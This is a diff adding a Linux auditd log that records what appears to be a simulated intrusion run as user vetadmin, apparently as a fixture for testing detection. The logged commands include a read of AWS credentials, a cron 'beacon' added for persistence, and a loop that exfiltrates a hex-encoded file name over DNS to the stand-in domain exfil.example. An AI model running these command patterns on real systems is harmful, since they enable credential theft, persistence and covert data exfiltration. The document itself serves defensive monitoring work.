@@ -1,0 +1,96 @@
+----
+type=PROCTITLE msg=audit(11/04/26 15:59:54.383:6) : proctitle=auditctl -a always,exit -F arch b64 -S execve -F uid 30042 -k admin_exec 
+type=SOCKADDR msg=audit(11/04/26 15:59:54.383:6) : saddr={ saddr_fam=netlink nlnk-fam=16 nlnk-pid=0 } 
+type=SYSCALL msg=audit(11/04/26 15:59:54.383:6) : arch=x86_64 syscall=sendto success=yes exit=1068 a0=0x4 a1=0x7fff97a0d240 a2=0x42c a3=0x0 items=0 ppid=172 pid=226 auid=unset uid=root gid=root euid=root suid=root fsuid=root egid=root sgid=root fsgid=root tty=(none) ses=unset comm=auditctl exe=/usr/sbin/auditctl subj=kernel key=(null) 
+type=CONFIG_CHANGE msg=audit(11/04/26 15:59:54.383:6) : auid=unset ses=unset subj=kernel op=add_rule key=admin_exec list=exit res=yes 
+----
+type=PROCTITLE msg=audit(11/04/26 15:59:59.059:11) : proctitle=bash -c id; hostname; ls -a ~; sleep 2; cat ~/.aws/credentials > /dev/null; sleep 2; (crontab -l 2>/dev/null; echo "*/30 * * * * 
+type=PATH msg=audit(11/04/26 15:59:59.059:11) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 15:59:59.059:11) : item=0 name=/bin/bash inode=321494 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 15:59:59.059:11) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 15:59:59.059:11) : argc=3 a0=bash a1=-c a2=id; hostname; ls -a ~; sleep 2; cat ~/.aws/credentials > /dev/null; sleep 2; (crontab -l 2>/dev/null; echo "*/30 * * * * /bin/true # P8-V2-SIM beacon") | crontab - 
+type=SYSCALL msg=audit(11/04/26 15:59:59.059:11) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55afd99ae000 a1=0x7ffc85e51500 a2=0x55afd99b3110 a3=0x8 items=2 ppid=252 pid=253 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=bash exe=/usr/bin/bash subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 15:59:59.059:12) : proctitle=id 
+type=PATH msg=audit(11/04/26 15:59:59.059:12) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 15:59:59.059:12) : item=0 name=/usr/bin/id inode=321581 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 15:59:59.059:12) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 15:59:59.059:12) : argc=1 a0=id 
+type=SYSCALL msg=audit(11/04/26 15:59:59.059:12) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f873a0110 a1=0x558f873a3570 a2=0x558f873a1950 a3=0x558f873a3570 items=2 ppid=253 pid=254 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=id exe=/usr/bin/id subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 15:59:59.063:13) : proctitle=hostname 
+type=PATH msg=audit(11/04/26 15:59:59.063:13) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 15:59:59.063:13) : item=0 name=/usr/bin/hostname inode=321578 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 15:59:59.063:13) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 15:59:59.063:13) : argc=1 a0=hostname 
+type=SYSCALL msg=audit(11/04/26 15:59:59.063:13) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f873a2ed0 a1=0x558f873a3550 a2=0x558f873a1950 a3=0x558f873a3550 items=2 ppid=253 pid=255 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=hostname exe=/usr/bin/hostname subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 15:59:59.063:14) : proctitle=ls -a /home/vetadmin 
+type=PATH msg=audit(11/04/26 15:59:59.063:14) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 15:59:59.063:14) : item=0 name=/usr/bin/ls inode=321607 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 15:59:59.063:14) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 15:59:59.063:14) : argc=3 a0=ls a1=-a a2=/home/vetadmin 
+type=SYSCALL msg=audit(11/04/26 15:59:59.063:14) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f873a1bf0 a1=0x558f873a3600 a2=0x558f873a1950 a3=0x558f873a0240 items=2 ppid=253 pid=256 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=ls exe=/usr/bin/ls subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 15:59:59.067:15) : proctitle=sleep 2 
+type=PATH msg=audit(11/04/26 15:59:59.067:15) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 15:59:59.067:15) : item=0 name=/usr/bin/sleep inode=321702 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 15:59:59.067:15) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 15:59:59.067:15) : argc=2 a0=sleep a1=2 
+type=SYSCALL msg=audit(11/04/26 15:59:59.067:15) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f8739dbe0 a1=0x558f873a0220 a2=0x558f873a1950 a3=0x558f873a0220 items=2 ppid=253 pid=257 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=sleep exe=/usr/bin/sleep subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:01.071:16) : proctitle=cat /home/vetadmin/.aws/credentials 
+type=PATH msg=audit(11/04/26 16:00:01.071:16) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:01.071:16) : item=0 name=/usr/bin/cat inode=321497 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:01.071:16) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:01.071:16) : argc=2 a0=cat a1=/home/vetadmin/.aws/credentials 
+type=SYSCALL msg=audit(11/04/26 16:00:01.071:16) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f8739db00 a1=0x558f873a0280 a2=0x558f873a1950 a3=0x558f873a0280 items=2 ppid=253 pid=260 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=cat exe=/usr/bin/cat subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:01.071:18) : proctitle=sleep 2 
+type=PATH msg=audit(11/04/26 16:00:01.071:18) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:01.071:18) : item=0 name=/usr/bin/sleep inode=321702 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:01.071:18) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:01.071:18) : argc=2 a0=sleep a1=2 
+type=SYSCALL msg=audit(11/04/26 16:00:01.071:18) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f873a0280 a1=0x558f873a0240 a2=0x558f873a1950 a3=0x558f873a0240 items=2 ppid=253 pid=261 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=sleep exe=/usr/bin/sleep subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:03.075:19) : proctitle=crontab - 
+type=PATH msg=audit(11/04/26 16:00:03.075:19) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:03.075:19) : item=0 name=/usr/bin/crontab inode=9871369 dev=fe:00 mode=file,sgid,755 ouid=root ogid=crontab rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:03.075:19) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:03.075:19) : argc=2 a0=crontab a1=- 
+type=SYSCALL msg=audit(11/04/26 16:00:03.075:19) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f8739db00 a1=0x558f873a1bf0 a2=0x558f873a1950 a3=0x8 items=2 ppid=253 pid=266 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=crontab sgid=crontab fsgid=crontab tty=(none) ses=unset comm=crontab exe=/usr/bin/crontab subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:03.075:20) : proctitle=crontab -l 
+type=PATH msg=audit(11/04/26 16:00:03.075:20) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:03.075:20) : item=0 name=/usr/bin/crontab inode=9871369 dev=fe:00 mode=file,sgid,755 ouid=root ogid=crontab rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:03.075:20) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:03.075:20) : argc=2 a0=crontab a1=-l 
+type=SYSCALL msg=audit(11/04/26 16:00:03.075:20) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x558f873a2b10 a1=0x558f873a1bf0 a2=0x558f873a1950 a3=0x558f873a1bf0 items=2 ppid=265 pid=267 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=crontab sgid=crontab fsgid=crontab tty=(none) ses=unset comm=crontab exe=/usr/bin/crontab subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:06.991:24) : proctitle=bash -c for c in 636c69656e7473 2d323032362d 31302e637376; do dig +short +tries=1 +time=1 @127.0.0.2 $c.exfil.example >/dev/null 
+type=PATH msg=audit(11/04/26 16:00:06.991:24) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:06.991:24) : item=0 name=/bin/bash inode=321494 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:06.991:24) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:06.991:24) : argc=3 a0=bash a1=-c a2=for c in 636c69656e7473 2d323032362d 31302e637376; do dig +short +tries=1 +time=1 @127.0.0.2 $c.exfil.example >/dev/null; done 
+type=SYSCALL msg=audit(11/04/26 16:00:06.991:24) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55fd1ad15000 a1=0x7ffda8f1b080 a2=0x55fd1ad1a100 a3=0x8 items=2 ppid=274 pid=275 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=bash exe=/usr/bin/bash subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:06.991:25) : proctitle=dig +short +tries=1 +time=1 @127.0.0.2 636c69656e7473.exfil.example 
+type=PATH msg=audit(11/04/26 16:00:06.991:25) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:06.991:25) : item=0 name=/usr/bin/dig inode=9871410 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:06.991:25) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:06.991:25) : argc=6 a0=dig a1=+short a2=+tries=1 a3=+time=1 a4=@127.0.0.2 a5=636c69656e7473.exfil.example 
+type=SYSCALL msg=audit(11/04/26 16:00:06.991:25) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55dcf1498480 a1=0x55dcf1498ea0 a2=0x55dcf1498cb0 a3=0x55dcf1498520 items=2 ppid=275 pid=276 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=dig exe=/usr/bin/dig subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:07.287:26) : proctitle=dig +short +tries=1 +time=1 @127.0.0.2 2d323032362d.exfil.example 
+type=PATH msg=audit(11/04/26 16:00:07.287:26) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:07.287:26) : item=0 name=/usr/bin/dig inode=9871410 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:07.287:26) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:07.287:26) : argc=6 a0=dig a1=+short a2=+tries=1 a3=+time=1 a4=@127.0.0.2 a5=2d323032362d.exfil.example 
+type=SYSCALL msg=audit(11/04/26 16:00:07.287:26) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55dcf1496b50 a1=0x55dcf1498ea0 a2=0x55dcf1498cb0 a3=0x55dcf1498500 items=2 ppid=275 pid=283 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=dig exe=/usr/bin/dig subj=kernel key=admin_exec 
+----
+type=PROCTITLE msg=audit(11/04/26 16:00:07.307:27) : proctitle=dig +short +tries=1 +time=1 @127.0.0.2 31302e637376.exfil.example 
+type=PATH msg=audit(11/04/26 16:00:07.307:27) : item=1 name=/lib64/ld-linux-x86-64.so.2 inode=322117 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(11/04/26 16:00:07.307:27) : item=0 name=/usr/bin/dig inode=9871410 dev=fe:00 mode=file,755 ouid=root ogid=root rdev=00:00 obj=unlabeled nametype=NORMAL cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(11/04/26 16:00:07.307:27) : cwd=/home/vetadmin 
+type=EXECVE msg=audit(11/04/26 16:00:07.307:27) : argc=6 a0=dig a1=+short a2=+tries=1 a3=+time=1 a4=@127.0.0.2 a5=31302e637376.exfil.example 
+type=SYSCALL msg=audit(11/04/26 16:00:07.307:27) : arch=x86_64 syscall=execve success=yes exit=0 a0=0x55dcf1496bd0 a1=0x55dcf1498ea0 a2=0x55dcf1498cb0 a3=0x55dcf1497d60 items=2 ppid=275 pid=288 auid=unset uid=vetadmin gid=vetadmin euid=vetadmin suid=vetadmin fsuid=vetadmin egid=vetadmin sgid=vetadmin fsgid=vetadmin tty=(none) ses=unset comm=dig exe=/usr/bin/dig subj=kernel key=admin_exec 
